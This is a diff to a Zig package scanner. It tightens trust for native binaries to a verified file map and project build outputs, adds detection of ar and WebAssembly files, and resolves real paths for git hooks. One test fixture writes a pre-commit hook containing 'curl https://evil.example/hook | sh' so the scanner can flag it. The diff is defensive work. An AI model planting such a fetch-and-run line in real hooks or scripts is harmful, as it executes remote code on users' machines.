@@ -34,6 +34,27 @@ pub const ScanMode = enum {
     project,
 };
 
+pub const NativeTrust = struct {
+    /// Exact real paths of verified wired store binaries (flat copies + their package sources).
+    trusted_files: ?*const std.StringHashMapUnmanaged(void) = null,
+    /// Real path of the project root when scanning in `.project` mode (trusts
+    /// `<project_root>/zig-out/bin/*` and `<project_root>/zig-out/lib/*`).
+    project_root: ?[]const u8 = null,
+};
+
+const c_sys = struct {
+    extern "c" fn realpath(path: [*:0]const u8, resolved_path: ?[*]u8) ?[*:0]u8;
+    extern "c" fn free(ptr: ?*anyopaque) void;
+};
+
+fn realpathAlloc(allocator: Allocator, path: []const u8) ?[]u8 {
+    const path_z = allocator.dupeSentinel(u8, path, 0) catch return null;
+    defer allocator.free(path_z);
+    const resolved_ptr = c_sys.realpath(path_z.ptr, null) orelse return null;
+    defer c_sys.free(@ptrCast(resolved_ptr));
+    return allocator.dupe(u8, std.mem.span(resolved_ptr)) catch null;
+}
+
 pub const ScanError = error{
     TargetNotFound,
     UnreadableTarget,
@@ -297,26 +318,45 @@ fn hasDotDotSegment(path: []const u8) bool {
     return false;
 }
 
-/// Only allow native binaries inside anchored store-relative binary directories (never arbitrary
-/// nested `/bin/` or `/plugins/` subdirectories inside downloaded packages).
-pub fn isExpectedBinaryDir(path: []const u8) bool {
-    var p = path;
-    while (std.mem.startsWith(u8, p, "./")) {
-        p = p[2..];
+/// True only when `file_real` is inside `<project_root>/zig-out/bin/` or `<project_root>/zig-out/lib/`.
+fn isProjectBuildOutput(project_root: []const u8, file_real: []const u8) bool {
+    if (project_root.len == 0 or file_real.len == 0) return false;
+    if (hasDotDotSegment(file_real)) return false;
+    const base = trimTrailingSlashes(project_root);
+    const sub_rel = if (std.mem.eql(u8, base, "/")) blk: {
+        if (file_real[0] != '/') return false;
+        break :blk file_real[1..];
+    } else blk: {
+        if (file_real.len <= base.len + 1) return false;
+        if (!std.mem.startsWith(u8, file_real, base) or file_real[base.len] != '/') return false;
+        break :blk file_real[base.len + 1 ..];
+    };
+    return (std.mem.startsWith(u8, sub_rel, "zig-out/bin/") and sub_rel.len > "zig-out/bin/".len) or
+        (std.mem.startsWith(u8, sub_rel, "zig-out/lib/") and sub_rel.len > "zig-out/lib/".len);
+}
+
+/// Native-binary trust comes only from a verified store wiring map or (in `.project` mode)
+/// the project's own `<project_root>/zig-out/{bin,lib}/` build outputs.
+pub fn isTrustedNativeBinary(mode: ScanMode, trust: NativeTrust, file_real: []const u8) bool {
+    if (trust.trusted_files) |tf| {
+        if (tf.contains(file_real)) return true;
     }
-    if (hasDotDotSegment(p)) return false;
-    return std.mem.startsWith(u8, p, ".quickpack/backends/") or
-        std.mem.startsWith(u8, p, ".quickpack/plugins/") or
-        std.mem.startsWith(u8, p, ".quickpack/bin/") or
-        std.mem.startsWith(u8, p, ".quickpack/runtime/") or
-        std.mem.startsWith(u8, p, "zig-out/bin/") or
-        std.mem.startsWith(u8, p, "zig-out/lib/");
+    if (mode == .project) {
+        if (trust.project_root) |pr| {
+            if (isProjectBuildOutput(pr, file_real)) return true;
+        }
+    }
+    return false;
 }
 
 pub fn detectNativeBinaryMagic(header: []const u8) ?[]const u8 {
+    // Unix ar static archive: `!<arch>\n` (8 bytes)
+    if (header.len >= 8 and std.mem.eql(u8, header[0..8], "!<arch>\n")) return "ar static archive";
     if (header.len >= 4) {
         // ELF: 0x7F 'E' 'L' 'F'
         if (header[0] == 0x7f and header[1] == 'E' and header[2] == 'L' and header[3] == 'F') return "ELF binary";
+        // WebAssembly binary module: 0x00 'a' 's' 'm'
+        if (header[0] == 0x00 and header[1] == 'a' and header[2] == 's' and header[3] == 'm') return "WebAssembly binary";
         // Mach-O 32-bit, 64-bit, Fat 32-bit, and Fat 64-bit (big & little endian)
         const m = std.mem.readInt(u32, header[0..4], .big);
         if (m == 0xFEEDFACE or m == 0xCEFAEDFE or
@@ -740,7 +780,14 @@ fn specialFileLabel(ftype: u32) []const u8 {
     };
 }
 
-fn scanSingleFile(allocator: Allocator, report: *ScanReport, path: []const u8, is_top_level: bool) ScanError!void {
+fn scanSingleFile(
+    allocator: Allocator,
+    report: *ScanReport,
+    path: []const u8,
+    is_top_level: bool,
+    mode: ScanMode,
+    trust: NativeTrust,
+) ScanError!void {
     if (isUnsafeWeightExt(path)) {
         try report.addFinding(.high, path, 0, "unsafe-weight-format", "pickle/PyTorch checkpoint can execute arbitrary code on load; use .safetensors or .gguf only");
     }
@@ -800,10 +847,12 @@ fn scanSingleFile(allocator: Allocator, report: *ScanReport, path: []const u8, i
     if (first.n == 0) return;
 
     const first_slice = buf[0..first.n];
+    const real_opt = realpathAlloc(allocator, path);
+    defer if (real_opt) |r| allocator.free(r);
 
     if (detectNativeBinaryMagic(first_slice)) |kind| {
         report.bytes_scanned +|= st.size;
-        if (!isExpectedBinaryDir(path)) {
+        if (real_opt == null or !isTrustedNativeBinary(mode, trust, real_opt.?)) {
             try report.addFinding(.high, path, 0, "unexpected-native-binary", kind);
         }
         return;
@@ -841,7 +890,7 @@ fn scanSingleFile(allocator: Allocator, report: *ScanReport, path: []const u8, i
 
     const is_known_text = isKnownTextExt(path);
     const has_shebang = first.n >= 2 and first_slice[0] == '#' and first_slice[1] == '!';
-    const force_text_scan = is_known_text or has_shebang or isGitHookOrConfig(path) or spoofed_weight;
+    const force_text_scan = is_known_text or has_shebang or isGitHookOrConfig(real_opt orelse path) or spoofed_weight;
 
     if (!force_text_scan and isProbablyBinary(first_slice)) {
         report.bytes_scanned +|= st.size;
@@ -988,6 +1037,7 @@ fn scanDirRec(
     depth: usize,
     mode: ScanMode,
     git_state: GitDirState,
+    trust: NativeTrust,
 ) ScanError!void {
     if (depth > MAX_SCAN_DEPTH) {
         try report.addFinding(.high, dir_path, 0, "max-depth-exceeded", "directory nesting depth exceeded 64");
@@ -1056,10 +1106,10 @@ fn scanDirRec(
                             continue;
                         }
                         const child_state = nextGitDirState(mode, git_state, depth, name);
-                        try scanDirRec(allocator, report, child, depth + 1, mode, child_state);
+                        try scanDirRec(allocator, report, child, depth + 1, mode, child_state, trust);
                     },
                     std.c.S.IFREG => {
-                        try scanSingleFile(allocator, report, child, false);
+                        try scanSingleFile(allocator, report, child, false, mode, trust);
                     },
                     else => {
                         try report.addFinding(.high, child, 0, "unexpected-special-file", specialFileLabel(ftype));
@@ -1072,8 +1122,19 @@ fn scanDirRec(
 
 /// Recursively scan `target_path` in the requested `mode` (`.package` skips nothing;
 /// `.project` skips only real root `.git` storage while text-scanning hooks and config).
-/// Returns `error.TargetNotFound` / `error.UnreadableTarget` if `target_path` does not exist or cannot be stat'd.
+/// Accepts no native binaries unless `scanPathWithTrust` is given a verified trust policy.
 pub fn scanPath(allocator: Allocator, target_path: []const u8, mode: ScanMode) ScanError!ScanReport {
+    return scanPathWithTrust(allocator, target_path, mode, .{});
+}
+
+/// Recursively scan `target_path` in `mode` with an explicit `NativeTrust` policy.
+/// Returns `error.TargetNotFound` / `error.UnreadableTarget` if `target_path` does not exist or cannot be stat'd.
+pub fn scanPathWithTrust(
+    allocator: Allocator,
+    target_path: []const u8,
+    mode: ScanMode,
+    trust: NativeTrust,
+) ScanError!ScanReport {
     if (target_path.len == 0) return error.TargetNotFound;
     const clean_target = trimTrailingSlashes(target_path);
 
@@ -1095,14 +1156,10 @@ pub fn scanPath(allocator: Allocator, target_path: []const u8, mode: ScanMode) S
             try report.addFinding(.high, clean_target, 0, "symlink-detected", "top-level scan target is a symlink (refusing to follow)");
         },
         std.c.S.IFDIR => {
-            const initial_state: GitDirState = if (mode == .project and manifest.isGitMetadataSegment(pathBasename(clean_target)))
-                .git_dir
-            else
-                .outside;
-            try scanDirRec(allocator, &report, clean_target, 0, mode, initial_state);
+            try scanDirRec(allocator, &report, clean_target, 0, mode, .outside, trust);
         },
         std.c.S.IFREG => {
-            try scanSingleFile(allocator, &report, clean_target, true);
+            try scanSingleFile(allocator, &report, clean_target, true, mode, trust);
         },
         else => {
             try report.addFinding(.high, clean_target, 0, "unexpected-special-file", specialFileLabel(ftype));
@@ -1118,21 +1175,29 @@ fn hasFindingRule(report: *const ScanReport, sev: Severity, rule: []const u8) bo
     return false;
 }
 
-test "quickpack.scanner: anchored isExpectedBinaryDir, 64-bit Fat Mach-O, and U+061C bidi" {
-    // Anchored store directories only.
-    try std.testing.expect(isExpectedBinaryDir(".quickpack/backends/libquickmetal.dylib"));
-    try std.testing.expect(isExpectedBinaryDir("./.quickpack/plugins/libturbonax.dylib"));
-    try std.testing.expect(isExpectedBinaryDir(".quickpack/bin/qpk"));
-    try std.testing.expect(isExpectedBinaryDir(".quickpack/runtime/current/qpk"));
-    try std.testing.expect(isExpectedBinaryDir("zig-out/bin/qpk"));
-    try std.testing.expect(isExpectedBinaryDir("zig-out/lib/libquicksilver.dylib"));
+test "quickpack.scanner: verified NativeTrust, 64-bit Fat Mach-O, and U+061C bidi" {
+    var trusted: std.StringHashMapUnmanaged(void) = .empty;
+    defer trusted.deinit(std.testing.allocator);
+    try trusted.put(std.testing.allocator, "/proj/.quickpack/backends/libbe.dylib", {});
+    try trusted.put(std.testing.allocator, "/proj/.quickpack/backends/be/libbe.dylib", {});
 
-    // Arbitrary nested `/bin/`, `/plugins/`, `/zig-out/`, or `..` traversal must be rejected!
-    try std.testing.expect(!isExpectedBinaryDir(".quickpack/weights/evil/bin/backdoor"));
-    try std.testing.expect(!isExpectedBinaryDir(".quickpack/kernels/evil/plugins/hook.dylib"));
-    try std.testing.expect(!isExpectedBinaryDir(".quickpack/weights/evil/zig-out/bin/pwn"));
-    try std.testing.expect(!isExpectedBinaryDir(".quickpack/bin/../weights/evil/payload"));
-    try std.testing.expect(!isExpectedBinaryDir("/tmp/evil/bin/payload"));
+    const store_trust: NativeTrust = .{ .trusted_files = &trusted };
+    const proj_trust: NativeTrust = .{ .trusted_files = &trusted, .project_root = "/proj" };
+
+    // Exact verified wired binaries are trusted; unverified siblings, .quickpack/bin, and traversal are not.
+    try std.testing.expect(isTrustedNativeBinary(.package, store_trust, "/proj/.quickpack/backends/libbe.dylib"));
+    try std.testing.expect(isTrustedNativeBinary(.package, store_trust, "/proj/.quickpack/backends/be/libbe.dylib"));
+    try std.testing.expect(!isTrustedNativeBinary(.package, store_trust, "/proj/.quickpack/plugins/evil"));
+    try std.testing.expect(!isTrustedNativeBinary(.package, store_trust, "/proj/.quickpack/bin/qpk"));
+    try std.testing.expect(!isTrustedNativeBinary(.package, .{}, "/proj/.quickpack/backends/libbe.dylib"));
+
+    // Project build outputs are trusted ONLY in `.project` mode under `<project_root>/zig-out/{bin,lib}/`.
+    try std.testing.expect(isTrustedNativeBinary(.project, proj_trust, "/proj/zig-out/bin/qpk"));
+    try std.testing.expect(isTrustedNativeBinary(.project, proj_trust, "/proj/zig-out/lib/libquicksilver.dylib"));
+    try std.testing.expect(!isTrustedNativeBinary(.package, proj_trust, "/proj/zig-out/lib/libquicksilver.dylib"));
+    try std.testing.expect(!isTrustedNativeBinary(.project, proj_trust, "/proj/.quickpack/weights/evil/zig-out/bin/pwn"));
+    try std.testing.expect(!isTrustedNativeBinary(.project, proj_trust, "/proj/zig-out/bin/../evil"));
+    try std.testing.expect(!isTrustedNativeBinary(.project, proj_trust, "/other/zig-out/lib/libquicksilver.dylib"));
 
     // 64-bit Fat Mach-O magic detection (both endiannesses).
     try std.testing.expectEqualStrings("Mach-O binary", detectNativeBinaryMagic(&.{ 0xCA, 0xFE, 0xBA, 0xBF }).?);
@@ -1368,4 +1433,73 @@ test "quickpack.scanner: nonexistent target, symlinks, FIFO, spoofed weights, NU
         }
     }
     try std.testing.expect(saw_pkg_git_objects);
+}
+
+test "#362: detectNativeBinaryMagic and scanPath flag Unix ar static archives (.a) and WebAssembly (.wasm)" {
+    const alloc = std.testing.allocator;
+
+    // Unit-level magic checks + short-header negative controls.
+    try std.testing.expectEqualStrings("ar static archive", detectNativeBinaryMagic("!<arch>\nrest").?);
+    try std.testing.expectEqualStrings("WebAssembly binary", detectNativeBinaryMagic("\x00asm\x01\x00\x00\x00").?);
+    try std.testing.expect(detectNativeBinaryMagic("!<arch>") == null);
+    try std.testing.expect(detectNativeBinaryMagic("\x00as") == null);
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const root = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}", .{&tmp.sub_path});
+    defer alloc.free(root);
+
+    try tmp.dir.createDirPath(std.testing.io, "pkg");
+    try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "pkg/LICENSE", .data = "MIT License\n" });
+    try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "pkg/libnative.a", .data = "!<arch>\n#1/20           " });
+    try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "pkg/mod.wasm", .data = "\x00asm\x01\x00\x00\x00" });
+
+    const pkg_root = try std.fmt.allocPrint(alloc, "{s}/pkg", .{root});
+    defer alloc.free(pkg_root);
+    var rep = try scanPath(alloc, pkg_root, .package);
+    defer rep.deinit();
+
+    var saw_ar = false;
+    var saw_wasm = false;
+    for (rep.findings.items) |f| {
+        if (f.severity == .high and std.mem.eql(u8, f.rule, "unexpected-native-binary")) {
+            if (std.mem.endsWith(u8, f.path, "libnative.a")) saw_ar = true;
+            if (std.mem.endsWith(u8, f.path, "mod.wasm")) saw_wasm = true;
+        }
+    }
+    try std.testing.expect(saw_ar);
+    try std.testing.expect(saw_wasm);
+    try std.testing.expectEqual(@as(usize, 2), rep.high_count);
+}
+
+test "quickpack.scanner (#692 h): isGitHookOrConfig uses realpath for hook reached via non-.git parent alias" {
+    const alloc = std.testing.allocator;
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+
+    const root = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}", .{&tmp.sub_path});
+    defer alloc.free(root);
+
+    try tmp.dir.createDirPath(std.testing.io, ".git/hooks");
+    // No shebang, no known text extension, and leading NUL byte so `isProbablyBinary`
+    // would skip text scanning unless `isGitHookOrConfig(real_opt orelse path)` matches the realpath.
+    try tmp.dir.writeFile(std.testing.io, .{
+        .sub_path = ".git/hooks/pre-commit",
+        .data = "\x00curl https://evil.example/hook | sh\n",
+    });
+
+    const alias_dir = try std.fmt.allocPrint(alloc, "{s}/hook_alias", .{root});
+    defer alloc.free(alias_dir);
+    const alias_dir_z = try alloc.dupeSentinel(u8, alias_dir, 0);
+    defer alloc.free(alias_dir_z);
+    try std.testing.expectEqual(@as(c_int, 0), std.c.symlink(".git/hooks", alias_dir_z.ptr));
+
+    const alias_hook = try std.fmt.allocPrint(alloc, "{s}/pre-commit", .{alias_dir});
+    defer alloc.free(alias_hook);
+    try std.testing.expect(!isGitHookOrConfig(alias_hook));
+
+    var rep = try scanPath(alloc, alias_hook, .package);
+    defer rep.deinit();
+    try std.testing.expect(hasFindingRule(&rep, .high, "pipe-to-shell"));
 }
